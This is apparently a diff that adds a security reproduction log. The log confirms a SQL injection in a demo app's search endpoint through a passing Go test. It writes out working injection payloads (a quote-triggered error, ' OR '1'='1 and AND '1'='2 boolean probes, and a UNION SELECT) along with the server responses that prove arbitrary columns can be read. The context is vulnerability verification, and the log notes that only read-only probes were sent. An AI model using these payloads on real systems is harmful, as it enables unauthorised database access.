@@ -1,0 +1,22 @@
+$ go -C ./work/repro-1 test -count=1 ./findings/fnd_0240baab/...
+ok  	exocomp-repro/findings/fnd_0240baab	0.006s
+exit code: 0
+
+Verbose run assertion line:
+  fnd_0240baab REPRODUCED: error-based (SQL error: unrecognized token: "'"), boolean TRUE/FALSE = 2/0 rows (baseline 1), UNION row rendered as #999 <strong>exocomp-union-proof</strong>
+
+Observed (all read-only GETs, no database dump):
+  1) GET /search?q='                        -> 500 text/plain "SQL error: unrecognized token: \"'\"\n"
+  2) GET /search?q=Welcome                  -> 200, 1 row  (#1 Welcome)
+  3) GET /search?q=' OR '1'='1              -> 200, 2 rows (#1 Welcome, #2 TODO: Find the hidden flag.)
+  4) GET /search?q=x' AND '1'='2            -> 200, 0 rows (<ul></ul>)
+  5) GET /search?q=' UNION SELECT 999,'exocomp-union-proof','z'--
+                                            -> 200, 3 rows incl. "#999 <strong>exocomp-union-proof</strong>: z"
+                                               (injected row, id 999 does not exist in the DB)
+  6) GET /search?q=exocomp-union-proof      -> 200, 0 rows (control: q is NOT reflected into the HTML,
+                                               so the marker in step 5 can only have come from the SQL result set)
+
+Minimal data-access proof: the UNION probe shows attacker-supplied column values are
+placed into the result set, i.e. arbitrary SQL expressions / columns can be read out.
+The whole database was NOT dumped - only the two pre-existing demo notes and the single
+injected probe row are displayed.
